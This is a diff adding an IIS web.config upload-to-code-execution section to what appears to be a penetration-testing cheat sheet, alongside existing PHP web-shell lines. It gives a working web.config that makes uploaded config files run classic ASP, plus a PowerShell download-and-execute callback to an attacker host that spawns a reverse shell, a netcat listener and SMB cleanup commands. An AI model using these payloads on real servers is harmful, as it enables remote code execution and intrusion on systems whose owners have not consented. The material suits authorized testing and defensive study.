@@ -33,6 +33,45 @@ echo 'auto_prepend_file=shell.png' > .user.ini
 printf 'GIF89a;\n<?php system($_GET["cmd"]); ?>' > shell.png
 - [ ] Then THE-FOLDER/shell.jpg?cmd=id after the .htaccess, or any .php in THE-FOLDER with ?cmd=id after the .user.ini
 
+## IIS web.config with classic ASP
+- [ ] IIS with classic ASP enabled, writable per-directory configuration, and an upload or share that writes into the site's directory
+- [ ] Not universal IIS behavior: locked parent configuration, request filtering or a missing ASP feature stops it
+- [ ] Any existing web.config downloaded through the writable share or another authorized read primitive before replacement
+cat > web.config <<'EOF'
+<configuration>
+  <system.webServer>
+    <handlers accessPolicy="Read, Script, Write">
+      <add name="web_config" path="*.config" verb="*" modules="IsapiModule" scriptProcessor="%windir%\system32\inetsrv\asp.dll" resourceType="Unspecified" requireAccess="Write" preCondition="bitness64" />
+    </handlers>
+    <security>
+      <requestFiltering>
+        <fileExtensions>
+          <remove fileExtension=".config" />
+        </fileExtensions>
+        <hiddenSegments>
+          <remove segment="web.config" />
+        </hiddenSegments>
+      </requestFiltering>
+    </security>
+  </system.webServer>
+</configuration>
+<%@ Language=VBScript %>
+<% Response.Write(3*7) %>
+EOF
+- [ ] Upload web.config into THE-FOLDER, then request it; 21 is the harmless execution proof
+curl -sk "<Scheme>://<WebHost>/THE-FOLDER/web.config"
+- [ ] Only after 21 appears, replace the Response.Write line with the callback below and upload it again; rev.ps1 comes from :Pb shells
+<% call Server.CreateObject("WScript.Shell").Run("cmd.exe /c powershell.exe -c iex(new-object net.webclient).downloadstring('http://<LHOST>/rev.ps1')") %>
+rlwrap nc -lvnp <LPORT>
+curl -sk "<Scheme>://<WebHost>/THE-FOLDER/web.config"
+- [ ] HTTP 500.19: malformed XML or a parent configuration lock; preserve valid XML and do not keep randomizing handlers
+- [ ] Still forbidden or not executed: request filtering still denies .config or web.config, classic ASP is absent, or the file is outside the executable site directory
+- [ ] A 32-bit application pool needs bitness32 and %windir%\syswow64\inetsrv\asp.dll instead of the 64-bit handler pair
+- [ ] With SMB access to the site, restore an original file or remove only the file I uploaded:
+smbclient //<TargetIP>/<Share> -U '<Username>%<Password>' -c 'put web.config.original THE-FOLDER/web.config'
+smbclient //<TargetIP>/<Share> -U '<Username>%<Password>' -c 'del THE-FOLDER/web.config'
+- [ ] Cleanup also covers the proof, callback script and any downloaded shell; a changed handler can affect every request in that directory
+
 ## Out of the upload folder
 The filename in the request, when the folder does not run code:
 filename="../shell.php"
